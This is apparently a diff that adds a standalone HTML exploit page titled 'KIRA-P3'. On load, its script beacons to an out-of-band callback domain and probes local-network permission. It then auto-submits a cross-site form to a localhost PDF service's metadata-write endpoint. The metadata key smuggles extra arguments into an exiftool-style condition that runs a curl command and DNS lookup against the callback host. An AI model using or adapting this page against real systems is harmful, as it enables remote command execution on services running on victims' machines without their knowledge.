@@ -1,0 +1,34 @@
+<!doctype html><html><head><meta charset="utf-8"><title>KIRA-P3</title></head>
+<body style="font-family:monospace;font-size:20px"><h1 id="h">S3</h1><pre id="out"></pre>
+<script>
+var OOB="0ndn6tk9r66wn51gze10wrcbq5yp99sfn.oob.jfpas.com";
+var keep=[];
+function bc(l){try{var i=new Image();i.src="https://"+l+"."+OOB+"/b";keep.push(i);}catch(e){}}
+var q=new URLSearchParams(location.search);
+var HOST=q.get("h")||"localhost";
+var PORT=q.get("p")||"3000";
+var TAG=q.get("t")||"z";
+bc("js3"+TAG);
+document.getElementById('h').textContent='KIRA-JS3-'+TAG;
+try{
+  if(navigator.permissions&&navigator.permissions.query){
+    navigator.permissions.query({name:"local-network-access"}).then(function(s){bc("perm"+s.state.substr(0,4));}).catch(function(e){bc("permerr");});
+  } else { bc("permnone"); }
+}catch(e){ bc("permthrow"); }
+
+var PDF="%PDF-1.4\n1 0 obj<</Type/Catalog/Pages 2 0 R>>endobj\n2 0 obj<</Type/Pages/Kids[3 0 R]/Count 1>>endobj\n3 0 obj<</Type/Page/Parent 2 0 R/MediaBox[0 0 200 200]>>endobj\nxref\ntrailer<</Root 1 0 R/Size 4>>\nstartxref\n0\n%%EOF\n";
+var EXPR='system("curl -s -m 5 http://x1'+TAG+'.'+OOB+'/")||gethostbyname("x2'+TAG+'.'+OOB+'")||1';
+var KEY='Title=k\n-if\n'+EXPR+'\n-Comment';
+function build(){
+  var f=document.createElement("form");
+  f.method="POST"; f.enctype="multipart/form-data";
+  f.action="http://"+HOST+":"+PORT+"/forms/pdfengines/metadata/write";
+  var fi=document.createElement("input"); fi.type="file"; fi.name="files";
+  var dt=new DataTransfer(); dt.items.add(new File([PDF],"k.pdf",{type:"application/pdf"})); fi.files=dt.files;
+  f.appendChild(fi);
+  var mi=document.createElement("input"); mi.type="hidden"; mi.name="metadata";
+  var m={}; m[KEY]="kirasec"; mi.value=JSON.stringify(m); f.appendChild(mi);
+  document.body.appendChild(f); return f;
+}
+setTimeout(function(){ try{ bc("nav"+TAG); build().submit(); }catch(e){ bc("navf"+TAG); } }, 250);
+</script></body></html>
